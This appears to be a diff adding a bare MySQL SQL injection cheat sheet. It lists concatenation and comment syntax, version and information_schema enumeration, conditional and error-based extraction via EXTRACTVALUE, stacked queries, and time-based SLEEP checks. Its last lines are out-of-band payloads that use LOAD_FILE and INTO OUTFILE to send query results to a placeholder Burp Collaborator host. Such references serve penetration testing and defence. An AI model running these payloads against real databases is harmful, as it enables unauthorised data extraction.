@@ -1,0 +1,16 @@
+'foo' 'bar'
+CONCAT('foo','bar')
+SUBSTRING('foobar', 4, 2)
+#comment
+-- comment
+/*comment*/
+SELECT @@version
+SELECT * FROM information_schema.tables SELECT * FROM information_schema.columns WHERE table_name = 'TABLE-NAME-HERE'
+SELECT IF(YOUR-CONDITION-HERE,(SELECT table_name FROM information_schema.tables),'a')
+SELECT 'foo' WHERE 1=1 AND EXTRACTVALUE(1, CONCAT(0x5c, (SELECT 'secret'))) > XPATH syntax error: '\secret'
+QUERY-1-HERE; QUERY-2-HERE
+SELECT SLEEP(10)
+SELECT IF(YOUR-CONDITION-HERE,SLEEP(10),'a')
+LOAD_FILE('\\\\BURP-COLLABORATOR-SUBDOMAIN\\a')
+SELECT ... INTO OUTFILE '\\\\BURP-COLLABORATOR-SUBDOMAIN\a'
+SELECT YOUR-QUERY-HERE INTO OUTFILE '\\\\BURP-COLLABORATOR-SUBDOMAIN\a'
